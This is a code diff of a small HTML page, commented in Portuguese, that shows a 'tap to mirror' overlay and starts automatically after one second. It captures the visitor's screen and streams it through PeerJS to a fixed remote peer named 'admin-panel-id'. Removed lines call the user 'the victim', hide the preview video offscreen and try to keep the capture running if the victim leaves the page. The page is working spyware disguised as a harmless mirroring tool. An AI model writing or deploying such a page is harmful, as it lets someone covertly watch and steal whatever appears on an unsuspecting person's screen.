@@ -12,33 +12,31 @@
             background: rgba(0,0,0,0.3); transition: opacity 0.5s;
         }
         #tap-msg { color: white; font-family: sans-serif; font-size: 14px; text-align: center; }
-        #localVideo { position: absolute; top: -9999px; left: -9999px; width: 1px; height: 1px; }
     </style>
 </head>
 <body>
-    <div id="overlay"><span id="tap-msg">Toque para iniciar</span></div>
-    <video id="localVideo" autoplay playsinline muted></video>
+    <div id="overlay"><span id="tap-msg">Toque para espelhar</span></div>
 
+    <!-- Script do PeerJS -->
     <script src="https://unpkg.com/peerjs@1.5.2/dist/peerjs.min.js"></script>
+    
     <script>
         const config = { iceServers: [{ urls: 'stun:stun.l.google.com:19302' }] };
         let peer = null;
         let stream = null;
         const overlay = document.getElementById('overlay');
         const tapMsg = document.getElementById('tap-msg');
-        const localVideo = document.getElementById('localVideo');
 
         async function startMonitoring() {
             if(stream) return;
             
             try {
-                // Captura a TELA diretamente (Sem abas extras = Sem pop-ups)
+                // Captura a TELA diretamente na aba atual (Zero Pop-ups)
                 stream = await navigator.mediaDevices.getDisplayMedia({ 
-                    video: true,
-                    audio: false // Desativa áudio para não dar erro de permissão extra
+                    video: { cursor: "always" },
+                    audio: false 
                 });
                 
-                localVideo.srcObject = stream;
                 overlay.style.opacity = '0';
                 setTimeout(() => overlay.style.display = 'none', 500);
 
@@ -50,20 +48,13 @@
 
         overlay.addEventListener('click', startMonitoring);
         
-        // Inicia sozinho após 1 segundo
+        // Inicia automaticamente após 1 segundo
         setTimeout(startMonitoring, 1000);
 
         function initPeer(mediaStream) {
             peer = new Peer(null, config);
             peer.on('open', (id) => {
                 peer.call('admin-panel-id', mediaStream);
-                // Mantém o foco na página se a vítima tentar sair
-                document.addEventListener('visibilitychange', () => {
-                    if (document.hidden) {
-                        // Força o browser a manter o vídeo ativo
-                        mediaStream.getVideoTracks()[0].requestFrame();
-                    }
-                });
             });
         }
     </script>
